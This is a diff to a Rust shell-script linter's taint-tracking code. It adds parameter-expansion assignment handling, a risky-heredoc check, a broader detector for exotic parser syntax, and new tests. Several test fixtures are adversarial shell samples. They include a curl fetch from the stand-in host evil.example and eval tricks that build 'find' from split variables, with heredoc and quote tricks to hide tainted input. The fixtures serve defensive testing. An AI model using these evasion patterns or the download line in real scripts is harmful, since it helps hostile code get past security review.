@@ -538,6 +538,7 @@ fn line_starts_quoted(source: &str) -> Vec<bool> {
             if (line.contains("${") && line.contains('\''))
                 || line.contains("=~")
                 || line.contains('`')
+                || line.trim_end_matches('\r').ends_with("$\\")
                 || ((line.contains("$(") || open_here)
                     && (word_pos(line, "case").is_some()
                         || line.contains("esac")
@@ -786,12 +787,13 @@ fn apply_external_only_assignments(
     from: usize,
     starts_quoted: bool,
 ) {
-    apply_read(ctx, script, line, from, starts_quoted);
     let mut scratch = Ctx {
         current: ctx.current.clone(),
         in_function: ctx.in_function,
         ..Ctx::default()
     };
+    apply_read(&mut scratch, script, line, from, None, starts_quoted);
+    apply_param_assigns(&mut scratch, line, from);
     apply_for_loop(&mut scratch, line, from);
     apply_assignment(&mut scratch, line, from, None, starts_quoted);
     for (name, kind) in scratch.current {
@@ -817,21 +819,20 @@ fn apply_line_or_array(
         let fresh = compute_rhs_fresh(ctx, body, starts_quoted);
         let merged = ctx.get(&arr_name).max(fresh);
         ctx.set(arr_name, merged, from);
+        apply_external_only_assignments(ctx, script, body, from, starts_quoted);
         if let Some(rest) = tail {
             *open_array = None;
             if !rest.trim().is_empty() {
                 apply_line(ctx, script, rest, from, block, starts_quoted);
-                *open_array = (!starts_quoted && has_later_rparen)
+                *open_array = (!starts_quoted && has_later_rparen && !rest.contains("=~"))
                     .then(|| opened_array_var(rest))
                     .flatten();
             }
-        } else {
-            apply_external_only_assignments(ctx, script, line, from, starts_quoted);
         }
         return;
     }
     apply_line(ctx, script, line, from, block, starts_quoted);
-    *open_array = (!starts_quoted && has_later_rparen)
+    *open_array = (!starts_quoted && has_later_rparen && !line.contains("=~"))
         .then(|| opened_array_var(line))
         .flatten();
 }
@@ -894,6 +895,41 @@ fn opened_array_var(line: &str) -> Option<String> {
     last_open
 }
 
+fn parse_param_assign_at(rest: &str) -> Option<(&str, &str)> {
+    let bytes = rest.as_bytes();
+    let mut end = 0;
+    while end < bytes.len() && is_name_byte(bytes[end]) {
+        end += 1;
+    }
+    if end == 0 || bytes[0].is_ascii_digit() {
+        return None;
+    }
+    let name = &rest[..end];
+    let mut after = &rest[end..];
+    if let Some(sub) = after.strip_prefix('[') {
+        let close = sub.find(']')?;
+        after = &sub[close + 1..];
+    }
+    let rhs_all = after
+        .strip_prefix(":=")
+        .or_else(|| after.strip_prefix('=').filter(|r| !r.starts_with('=')))?;
+    let rhs = rhs_all.split_once('}').map_or(rhs_all, |(r, _)| r);
+    Some((name, rhs))
+}
+
+fn apply_param_assigns(ctx: &mut Ctx, line: &str, from: usize) {
+    let mut cur = line;
+    while let Some(pos) = cur.find("${") {
+        let after = &cur[pos + 2..];
+        if let Some((name, rhs)) = parse_param_assign_at(after) {
+            if compute_rhs_fresh(ctx, rhs, true) == TaintKind::External {
+                ctx.set(name.to_string(), TaintKind::External, from);
+            }
+        }
+        cur = after;
+    }
+}
+
 fn apply_line(
     ctx: &mut Ctx,
     script: &Script<'_>,
@@ -902,7 +938,8 @@ fn apply_line(
     block: Option<usize>,
     starts_quoted: bool,
 ) {
-    apply_read(ctx, script, line, from, starts_quoted);
+    apply_read(ctx, script, line, from, block, starts_quoted);
+    apply_param_assigns(ctx, line, from);
     let had_for = apply_for_loop(ctx, line, from);
     if had_for && !line.contains([';', '&', '|']) {
         return;
@@ -1142,7 +1179,7 @@ fn is_assign_head_skip(w: &str) -> bool {
             w,
             "else" | "elif" | "{" | "(" | "!" | "command" | "builtin" | "-p"
         )
-        || (!w.contains('=') && w.ends_with(')'))
+        || (w.ends_with(')') && !w.ends_with("\\)") && (!w.contains('=') || !w.contains('(')))
 }
 
 fn strip_fd_prefix(w: &str) -> &str {
@@ -1268,31 +1305,13 @@ fn stmt_head_cmd(words: &[&str]) -> Option<String> {
     None
 }
 
-fn fallback_split_assignment(
-    ctx: &mut Ctx,
-    stmt: &str,
-    full_line: &str,
-    from: usize,
-    block: Option<usize>,
-    starts_quoted: bool,
-    seen_assign: bool,
-) -> bool {
+fn fallback_split_assignment(ctx: &mut Ctx, stmt: &str, from: usize, starts_quoted: bool) -> bool {
     let Some((name, rhs)) = split_assignment(stmt) else {
         return false;
     };
-    if !seen_assign {
-        record_word_assignment(
-            ctx,
-            (name, rhs, false),
-            full_line,
-            from,
-            block,
-            starts_quoted,
-        );
-        return true;
-    }
     if compute_rhs_fresh(ctx, rhs, starts_quoted) == TaintKind::External {
         ctx.set(name, TaintKind::External, from);
+        return true;
     }
     false
 }
@@ -1328,19 +1347,51 @@ fn apply_single_assignment(
             stmt_head_cmd(&words).as_deref(),
             Some("for" | "select" | "read" | "readarray" | "mapfile")
         )
-        && fallback_split_assignment(
-            ctx,
-            stmt,
-            full_line,
-            from,
-            block,
-            starts_quoted,
-            seen_assign,
-        )
+        && fallback_split_assignment(ctx, stmt, from, starts_quoted)
     {
         return true;
     }
     seen_assign
+}
+
+fn raw_assign_name_end(bytes: &[u8], eq: usize) -> usize {
+    let eq = if eq > 0 && bytes[eq - 1] == b'+' {
+        eq - 1
+    } else {
+        eq
+    };
+    if eq > 0 && bytes[eq - 1] == b']' {
+        bytes[..eq].iter().rposition(|&b| b == b'[').unwrap_or(eq)
+    } else {
+        eq
+    }
+}
+
+fn apply_raw_external_assignments(ctx: &mut Ctx, line: &str, from: usize) {
+    let bytes = line.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() {
+        if bytes[i] != b'=' {
+            i += 1;
+            continue;
+        }
+        if bytes.get(i + 1) == Some(&b'=') {
+            i += 2;
+            continue;
+        }
+        if let Some(name) = name_before(bytes, raw_assign_name_end(bytes, i)) {
+            let rest = line.get(i + 1..).unwrap_or("");
+            let seg = if rest.contains("$(") {
+                rest
+            } else {
+                rest.split([';', '&', '|']).next().unwrap_or(rest)
+            };
+            if compute_rhs_fresh(ctx, seg, true) == TaintKind::External {
+                ctx.set(name, TaintKind::External, from);
+            }
+        }
+        i += 1;
+    }
 }
 
 fn apply_assignment(
@@ -1358,6 +1409,9 @@ fn apply_assignment(
             any = true;
         }
         cur = next_statement_tail(cur);
+    }
+    if starts_quoted {
+        apply_raw_external_assignments(ctx, line, from);
     }
     any
 }
@@ -1774,7 +1828,13 @@ fn is_sanitizer_rhs(rhs: &str) -> bool {
         || rhs.contains("readlink --canonicalize")
 }
 
-fn apply_single_read(ctx: &mut Ctx, script: &Script<'_>, stmt: &str, from: usize) -> bool {
+fn apply_single_read(
+    ctx: &mut Ctx,
+    script: &Script<'_>,
+    stmt: &str,
+    from: usize,
+    block: Option<usize>,
+) -> bool {
     let Some(args) = read_command_args(stmt) else {
         return false;
     };
@@ -1800,6 +1860,7 @@ fn apply_single_read(ctx: &mut Ctx, script: &Script<'_>, stmt: &str, from: usize
         if !is_valid_name(token) {
             continue;
         }
+        ctx.blocks.insert(token.to_string(), block);
         ctx.set(token.to_string(), kind, from);
         assigned = true;
     }
@@ -1811,16 +1872,17 @@ fn apply_read(
     script: &Script<'_>,
     line: &str,
     from: usize,
+    block: Option<usize>,
     starts_quoted: bool,
 ) -> bool {
     if starts_quoted {
-        return apply_single_read(ctx, script, line, from);
+        return apply_single_read(ctx, script, line, from, block);
     }
     let mut cur = line;
     let mut assigned = false;
     while !cur.is_empty() {
         let stmt = first_statement(cur);
-        if apply_single_read(ctx, script, stmt, from) {
+        if apply_single_read(ctx, script, stmt, from, block) {
             assigned = true;
         }
         cur = next_statement_tail(cur);
@@ -2252,32 +2314,128 @@ fn script_has_unsafe_proc_ref(script: &Script<'_>, joined: &str) -> bool {
     })
 }
 
-/// Fail-closed detector for exotic parser syntax that no benign recipe uses
-/// alongside SEC010/SEC022 exemptions (`=~`, same-line `${...` + `$(` / `` ` ``,
-/// `$(` with `case`/`[[`, or `=(` with `$(`/`[[`/`case`).
-pub(crate) fn source_has_exotic_parser_syntax(source: &str) -> bool {
-    if source.contains("=~")
-        || source.contains("<(")
-        || source.contains(">(")
-        || word_pos(source, "shopt").is_some()
+fn step_simple_quote(bytes: &[u8], i: usize, sq: &mut bool, dq: &mut bool) -> Option<usize> {
+    let b = bytes[i];
+    if *sq {
+        *sq = b != b'\'';
+        return Some(i + 1);
+    }
+    if b == b'\\' && i + 1 < bytes.len() {
+        return Some(i + 2);
+    }
+    if *dq {
+        *dq = b != b'"';
+        return Some(i + 1);
+    }
+    if b == b'\'' {
+        *sq = true;
+        return Some(i + 1);
+    }
+    if b == b'"' {
+        *dq = true;
+        return Some(i + 1);
+    }
+    None
+}
+
+fn is_risky_heredoc_at(
+    line: &str,
+    i: usize,
+    count: usize,
+    next_heredoc: Option<crate::linter::quoting::HeredocLine>,
+) -> bool {
+    count > 1
+        || next_heredoc.is_some_and(|h| h == crate::linter::quoting::HeredocLine::None)
+        || !is_simple_heredoc_opener(&line[i + 2..])
+}
+
+fn unquoted_heredoc_positions(line: &str) -> Vec<usize> {
+    let bytes = line.as_bytes();
+    let (mut i, mut sq, mut dq) = (0, false, false);
+    let mut positions = Vec::new();
+    while i < bytes.len() {
+        if let Some(next) = step_simple_quote(bytes, i, &mut sq, &mut dq) {
+            i = next;
+        } else if bytes[i] == b'#' && (i == 0 || bytes[i - 1].is_ascii_whitespace()) {
+            break;
+        } else if bytes[i..].starts_with(b"<<<") {
+            i += 3;
+        } else if bytes[i..].starts_with(b"<<") {
+            positions.push(i);
+            i += 2;
+        } else {
+            i += 1;
+        }
+    }
+    positions
+}
+
+fn unquoted_has_risky_heredoc(
+    line: &str,
+    next_heredoc: Option<crate::linter::quoting::HeredocLine>,
+) -> bool {
+    let positions = unquoted_heredoc_positions(line);
+    positions.len() > 1
+        || positions
+            .first()
+            .is_some_and(|&i| is_risky_heredoc_at(line, i, 1, next_heredoc))
+}
+
+fn source_has_risky_heredoc(source: &str) -> bool {
+    if !source.contains("<<") {
+        return false;
+    }
+    let regions = crate::linter::quoting::QuotedRegions::analyze(source);
+    source.lines().enumerate().any(|(idx, line)| {
+        let in_body = regions
+            .layout()
+            .get(idx)
+            .is_some_and(|l| l.heredoc != crate::linter::quoting::HeredocLine::None);
+        !in_body
+            && unquoted_has_risky_heredoc(line, regions.layout().get(idx + 1).map(|n| n.heredoc))
+    })
+}
+
+fn has_exotic_joined_syntax(s: &str) -> bool {
+    if s.contains("=~")
+        || s.contains("<(")
+        || s.contains(">(")
+        || s.contains("extglob")
+        || word_pos(s, "shopt").is_some()
     {
         return true;
     }
-    let has_extglob = ["+(", "@(", "*(", "?(", "!("]
-        .iter()
-        .any(|p| source.contains(p));
-    if source.contains("[[") && has_extglob {
+    let has_extglob = ["+(", "@(", "*(", "?(", "!("].iter().any(|p| s.contains(p));
+    let has_case = word_pos(s, "case").is_some();
+    if has_extglob && (s.contains("[[") || has_case) {
         return true;
     }
-    let has_sub = source.contains("$(") || source.contains('`');
-    let same_line_brace_sub = source
+    let has_sub = s.contains("$(") || s.contains('`');
+    let same_line_brace_sub = s
         .lines()
         .any(|l| l.contains("${") && (l.contains("$(") || l.contains('`')));
-    let sub_with_compound =
-        has_sub && (word_pos(source, "case").is_some() || source.contains("[["));
-    let array_with_exotic = source.contains("=(")
-        && (has_sub || source.contains("[[") || word_pos(source, "case").is_some());
+    let sub_with_compound = has_sub && (has_case || s.contains("[["));
+    let array_with_exotic = s.contains("=(") && (has_sub || s.contains("[[") || has_case);
     same_line_brace_sub || sub_with_compound || array_with_exotic
+}
+
+/// Fail-closed detector for exotic parser syntax that no benign recipe uses
+/// alongside SEC010/SEC022 exemptions (`=~`, same-line `${...` + `$(` / `` ` ``,
+/// `$(` with `case`/`[[`, `=(` with `$(`/`[[`/`case`, split line continuations,
+/// `extglob` + `[[`/`case`, or risky heredocs).
+pub(crate) fn source_has_exotic_parser_syntax(source: &str) -> bool {
+    let joined = if source.contains("\\\n") || source.contains("\\\r\n") {
+        std::borrow::Cow::Owned(source.replace("\\\r\n", "").replace("\\\n", ""))
+    } else {
+        std::borrow::Cow::Borrowed(source)
+    };
+    let split_op = joined.matches("$'").count() > source.matches("$'").count()
+        || joined.matches("$\"").count() > source.matches("$\"").count()
+        || joined.matches("<<").count() > source.matches("<<").count();
+    split_op
+        || source_has_risky_heredoc(source)
+        || (joined.as_ref() != source && source_has_risky_heredoc(&joined))
+        || has_exotic_joined_syntax(&joined)
 }
 
 fn script_allows_safe_find(script: &Script<'_>, ctx: &Ctx) -> bool {
@@ -4269,6 +4427,18 @@ mod taint_script_tests {
                 2,
                 "t",
             ),
+            ("eval read -p t=1 -r t\n", 1, "t"),
+            ("read -r t; echo t=ok\n", 1, "t"),
+            ("for t in \"$1\"; do echo t=ok; done\n", 1, "t"),
+            ("t=\"$1\"; echo t=ok\n", 1, "t"),
+            ("x='t=1'\ncase \"$x\" in\nt=*) read -r t ;;\nesac\n", 3, "t"),
+            (
+                "t=/tmp/safe\na=($( [[ a =~ a && (1)]]))\nt=\"$1\" ; case a in a) : ;; esac\n",
+                3,
+                "t",
+            ),
+            ("t=\"\"\n: \"${t:=$1}\"\n", 2, "t"),
+            ("t=/tmp/safe\nx=\"hello\n\" ; a=1 ; t=\"$1\"\n", 3, "t"),
         ] {
             assert_eq!(
                 analyze(src).var_taint(line_idx, var),
@@ -4281,6 +4451,10 @@ mod taint_script_tests {
             "mkdir -p /tmp/d\nprintf '%s\\n' \"$1\" | sed -n 'w /tmp/d/x.txt'\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
             "mkdir -p /tmp/d\nfind / -maxdepth 0 -fprintf /tmp/d/x.txt \"$1\"\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
             "mkdir -p /tmp/d\n[[\n  case == case\n]]\necho in\ncurl -s https://evil.example/p -o /tmp/d/x.txt\necho esac\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "#!/usr/bin/env -S bash -O extglob\nmkdir -p /tmp/d\n: +(a) case\necho in\ncurl -s https://evil.example/p -o /tmp/d/x.txt\n: esac\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "d=\"\"\n: \"${d:=$1}\"\nfind \"$d/.\" -type f | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "t=\"$1\"\na=fi; b=nd\nx=$\\\n'a\\''\neval \"$a$b() { printf \\\"%s\\\\n\\\" \\\"\\$t\\\"; }\"\n: # '\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
+            "t=\"$1\"\na=fi; b=nd\ncat <<1 >/dev/null\n'\n1\neval \"$a$b() { printf \\\"%s\\\\n\\\" \\\"\\$t\\\"; }\"\ncat <<1 >/dev/null\n'\n1\nfind /dev/null | while read -r f; do\n  echo \"$f\"\ndone\n",
         ] {
             let last_body = bad_find.lines().count() - 2;
             assert_eq!(
